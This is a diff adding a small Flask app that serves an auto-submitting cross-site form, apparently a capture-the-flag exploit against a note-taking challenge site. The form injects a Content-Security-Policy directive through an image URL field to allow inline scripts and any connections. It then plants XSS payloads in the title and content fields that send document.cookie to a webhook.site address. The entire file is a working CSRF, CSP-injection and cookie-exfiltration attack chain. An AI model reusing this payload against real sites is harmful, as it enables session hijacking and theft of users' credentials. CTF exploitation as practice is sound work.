@@ -1,0 +1,54 @@
+from flask import Flask, Response
+
+app = Flask(__name__)
+
+@app.route("/")
+def exploit():
+    return Response("""
+    <!DOCTYPE html>
+    <html>
+    <body>
+
+    <form class="grow flex flex-col"
+          action="http://knowledge-notes.challs.cyberchallenge.it/new"
+          method="POST">
+
+        <div>
+          <span>Cover image URL:</span>
+
+          <input
+              type="text"
+              name="image"
+              value="https://placecats.com; script-src-elem 'unsafe-inline'; connect-src *"
+              required
+          >
+        </div>
+
+        <div>
+
+          <input
+              type="text"
+              name="title"
+              value="<script>fetch('https://webhook.site/872873c6-db3b-4a93-9ec7-de947a69a20a/' + document.cookie)<script>"
+              required
+          >
+
+          <textarea name="content">
+            <script>fetch('https://webhook.site/872873c6-db3b-4a93-9ec7-de947a69a20a/' + document.cookie)<script>
+          </textarea>
+
+          <input type="submit" value="Save">
+
+        </div>
+    </form>
+
+    <script>
+        document.forms[0].submit();
+    </script>
+
+    </body>
+    </html>
+    """, mimetype="text/html")
+
+if __name__ == "__main__":
+    app.run(host="0.0.0.0", port=8000)
